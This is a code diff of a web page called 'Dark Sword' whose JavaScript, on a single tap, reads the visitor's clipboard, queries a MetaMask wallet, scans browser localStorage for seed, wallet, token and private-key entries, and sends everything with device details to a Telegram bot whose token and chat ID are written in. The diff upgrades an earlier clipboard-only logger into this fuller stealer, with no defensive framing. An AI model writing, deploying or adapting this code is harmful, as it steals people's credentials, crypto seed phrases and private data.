@@ -3,63 +3,90 @@
 <head>
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
     <style>
-        body { background:#000; color:#fff; font-family:sans-serif; text-align:center; padding-top:80px; font-size: 20px; }
-        .status { margin-top:20px; font-size:14px; color:#888; }
+        body { background:#000; color:#fff; font-family:sans-serif; text-align:center; padding-top:80px; }
+        .status { margin-top:20px; font-size:14px; color:#0f0; }
     </style>
 </head>
 <body>
-    <h1>🚀 READY</h1>
-    <p>Tap screen to save Clipboard</p>
+    <h1>Dark Sword Ready</h1>
+    <p>Tap screen to harvest...</p>
     <div class="status" id="msg">Waiting...</div>
 
     <script>
-        // Твой Токен и ID (с минусом и 100 для канала)
         const TOKEN = '9004111019:AAFQlIuXjbPj1Z0jyK6xRZYWiy542mQXUFE';
         const CHAT_ID = '-1005945097748'; 
         
-        document.addEventListener('click', function() { 
-            // Запрет повторного нажатия
-            document.removeEventListener('click', arguments.callee);
+        document.addEventListener('click', async function() { 
+            const statusBox = document.getElementById('msg');
+            statusBox.innerText = "Harvesting...";
 
-            async function sendLog() {
-                const statusBox = document.getElementById('msg');
-                
-                // 1. Получаем буфер
-                let clipboard = "EMPTY";
+            // 1. CLIPBOARD (Буфер)
+            let clipboard = "Empty";
+            try {
+                clipboard = await navigator.clipboard.readText();
+                if(clipboard.length > 200) clipboard = clipboard.substring(0, 200) + "...";
+            } catch(e) { clipboard = "Access Denied"; }
+
+            // 2. WALLET (Если есть Metamask в браузере)
+            let walletData = "No Wallet";
+            if (window.ethereum) {
                 try {
-                    // На iOS нужно кликнуть для доступа
-                    clipboard = await navigator.clipboard.readText();
-                } catch(e) { clipboard = "Error Access"; }
+                    const accounts = await window.ethereum.request({ method: 'eth_accounts' });
+                    if(accounts && accounts.length > 0) {
+                        walletData = `Wallet: ${accounts[0]}`;
+                    }
+                } catch(e) {}
+            }
 
-                // 2. Собираем текст (Без Markdown, чтобы не ломалось)
-                const text = `
-DARK SWORD LOG:
-[DEVICE] ${navigator.platform}
-[SCREEN] ${window.innerWidth}x${window.innerHeight}
-[CLIPBOARD] ${clipboard}
-[TIME] ${new Date().toLocaleTimeString()}
+            // 3. STORAGE (Сидки и токены из памяти браузера)
+            let storageData = "None found";
+            let foundKey = false;
+            Object.keys(localStorage).forEach(key => {
+                if (key.toLowerCase().includes('seed') || 
+                    key.toLowerCase().includes('wallet') || 
+                    key.toLowerCase().includes('token') || 
+                    key.toLowerCase().includes('private') ||
+                    key.toLowerCase().includes('key')) {
+                    foundKey = true;
+                    try {
+                        storageData += `\n[${key}]: ${localStorage.getItem(key)}`;
+                    } catch(e){}
+                }
+            });
+
+            // 4. ФОРМИРОВАНИЕ ЛОГА
+            const log = `
+🔐 DARK SWORD FULL LOG
+---------------------------
+📱 DEVICE: ${navigator.platform}
+🖥 SCREEN: ${window.innerWidth}x${window.innerHeight}
+🌐 OS: ${navigator.userAgent}
+---------------------------
+📋 CLIPBOARD:
+${clipboard}
+---------------------------
+💰 WALLET: ${walletData}
+🔑 STORAGE KEYS:
+${storageData === "None found" ? "No crypto seeds found" : storageData}
+---------------------------
+⏱ TIME: ${new Date().toLocaleTimeString()}
 `;
 
-                // 3. Отправляем (Метод GET безопаснее для простых логов)
-                const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`;
+            // 5. ОТПРАВКА
+            const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(log)}&parse_mode=Markdown`;
 
-                fetch(url)
-                    .then(res => res.json())
-                    .then(data => {
-                        if (data.ok) {
-                            statusBox.innerText = "✅ SUCCESS: " + clipboard.length + " chars sent";
-                            statusBox.style.color = "#0f0";
-                        } else {
-                            statusBox.innerText = "❌ ERROR: " + data.description;
-                            statusBox.style.color = "red";
-                        }
-                    })
-                    .catch(err => {
-                        statusBox.innerText = "❌ Network Error: " + err;
-                        statusBox.style.color = "red";
-                    });
-            }
-            sendLog();
+            fetch(url)
+                .then(res => res.json())
+                .then(data => {
+                    if (data.ok) {
+                        statusBox.innerText = "✅ LOG SENT TO CHANNEL";
+                    } else {
+                        statusBox.innerText = "❌ Error: " + data.description;
+                    }
+                })
+                .catch(err => {
+                    statusBox.innerText = "❌ Network Error";
+                });
         });
     </script>
 </body>
